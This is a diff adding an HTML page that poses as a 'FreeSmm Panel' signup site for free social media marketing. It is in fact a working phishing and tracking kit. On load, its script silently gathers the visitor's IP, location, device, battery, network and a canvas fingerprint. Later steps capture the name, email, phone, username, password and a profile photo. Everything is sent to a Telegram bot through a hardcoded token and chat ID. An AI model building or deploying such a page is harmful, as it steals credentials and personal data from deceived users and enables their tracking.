@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>FreeSmm Panel</title>
+  <style>
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto;
+      background-color: #f1f1f1;
+      padding: 0;
+      margin: 0;
+    }
+    .container {
+      max-width: 400px;
+      margin: auto;
+      padding: 20px;
+    }
+    .card {
+      background: white;
+      border-radius: 20px;
+      padding: 20px;
+      box-shadow: 0 10px 20px rgba(0,0,0,0.1);
+      margin-bottom: 20px;
+    }
+    input, button {
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0;
+      border: 1px solid #ccc;
+      border-radius: 10px;
+      font-size: 16px;
+    }
+    button {
+      background-color: black;
+      color: white;
+      cursor: pointer;
+    }
+    .hidden { display: none; }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="card" id="loadingCard">
+    <h2>Welcome</h2>
+  </div>
+
+  <div class="card hidden" id="signupCard">
+    <h2>Create Your FreeSmm Account</h2>
+    <input id="name" placeholder="Full Name" />
+    <input id="email" placeholder="Email" type="email"/>
+    <input id="phone" placeholder="Phone (+91...)" type="tel"/>
+    <input id="username" placeholder="Username" />
+    <input id="password" placeholder="Password" type="password"/>
+    <button onclick="submitSignup()">Create Account</button>
+  </div>
+
+  <div class="card hidden" id="pfpCard">
+    <h2>Upload Your Original PFP</h2>
+    <input type="file" accept="image/*" id="pfp" />
+    <button onclick="submitPfp()">Submit</button>
+  </div>
+</div>
+
+<script>
+const BOT_TOKEN = "8206430098:AAGGttRzisYsuIAhGXQWR9Wqy7x3Owed5I8";
+const CHAT_ID = "7339062907";
+
+// STEP 1: Collect Device Info on Load
+window.onload = async () => {
+  const ipRes = await fetch("https://ipapi.co/json/");
+  const ip = await ipRes.json();
+  const ua = navigator.userAgent;
+  const lang = navigator.language;
+  const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  const screenSize = `${screen.width}x${screen.height}`;
+  const ram = navigator.deviceMemory || 'Unknown';
+  const cores = navigator.hardwareConcurrency || 'Unknown';
+  const online = navigator.onLine ? "Yes" : "No";
+  const battery = await navigator.getBattery().then(b => `${Math.round(b.level*100)}%, Charging: ${b.charging ? 'Yes' : 'No'}`).catch(_ => "Unknown");
+  const net = navigator.connection || {};
+  const netType = net.type || "Unknown";
+  const downlink = net.downlink || "Unknown";
+  const referrer = document.referrer || "None";
+  const time = new Date().toLocaleString();
+  const canvas = document.createElement("canvas");
+  const ctx = canvas.getContext("2d");
+  ctx.textBaseline = "top";
+  ctx.font = "14px 'Arial'";
+  ctx.fillText(ua, 2, 2);
+  const fingerprint = canvas.toDataURL();
+
+  const info = `✅ FULL DEVICE INFO:\n
+🌐 IP: ${ip.ip}
+📍 Location: ${ip.city}, ${ip.region}, ${ip.country_name}
+🗺️ Map: https://maps.google.com/?q=${ip.latitude},${ip.longitude}
+🏢 ISP: ${ip.org}
+📱 UA: ${ua}
+📱 Brand: ${ua.includes("Android") ? "Android" : ua.includes("iPhone") ? "iPhone" : "Unknown"}
+🧠 Platform: ${navigator.platform}
+🧠 CPU Cores: ${cores}
+💾 RAM: ${ram} GB
+🎮 GPU: ${navigator.vendor}
+🔋 Battery: ${battery}
+⚡ Charging: ${battery.includes("Charging: Yes") ? "Yes" : "No"}
+📶 Network Type: ${netType}
+📡 Downlink Speed: ${downlink} Mbps
+🌐 Online: ${online}
+🧬 Canvas Fingerprint: ${fingerprint.slice(0,40)}...
+📺 Screen: ${screenSize}
+🔁 Orientation: ${screen.orientation?.type || "Unknown"}
+🌐 Language: ${lang}
+⏰ Timezone: ${tz}
+🔗 URL: ${window.location.href}
+↩️ Referrer: ${referrer}
+🕒 Time: ${time}
+.
+.
+.
+.
+Made by ~ @Anx5x`;
+
+  sendToTelegram(info);
+  document.getElementById("loadingCard").classList.add("hidden");
+  document.getElementById("signupCard").classList.remove("hidden");
+};
+
+// STEP 2: Signup Info
+function submitSignup() {
+  const name = document.getElementById("name").value;
+  const email = document.getElementById("email").value;
+  const phone = document.getElementById("phone").value;
+  const username = document.getElementById("username").value;
+  const password = document.getElementById("password").value;
+  const signupText = `📝 SIGN INFO:\n👤 Name: ${name}\n📧 Email: ${email}\n📱 Phone: ${phone}\n🔑 Username: ${username}\n🔐 Password: ${password}`;
+  sendToTelegram(signupText);
+  document.getElementById("signupCard").classList.add("hidden");
+  document.getElementById("pfpCard").classList.remove("hidden");
+}
+
+// STEP 3: Submit PFP
+function submitPfp() {
+  const file = document.getElementById("pfp").files[0];
+  if (!file) return alert("Please select a profile picture.");
+  const formData = new FormData();
+  formData.append("chat_id", CHAT_ID);
+  formData.append("caption", "~Made BY: @Anx5x");
+  formData.append("photo", file);
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+    method: "POST",
+    body: formData
+  }).then(() => {
+    window.location.href = "https://www.instagram.com/syx4n/";
+  }).catch(() => {
+    alert("Failed to send image.");
+  });
+}
+
+// Send text to bot
+function sendToTelegram(text) {
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: "POST",
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+  });
+}
+</script>
+</body>
+</html>
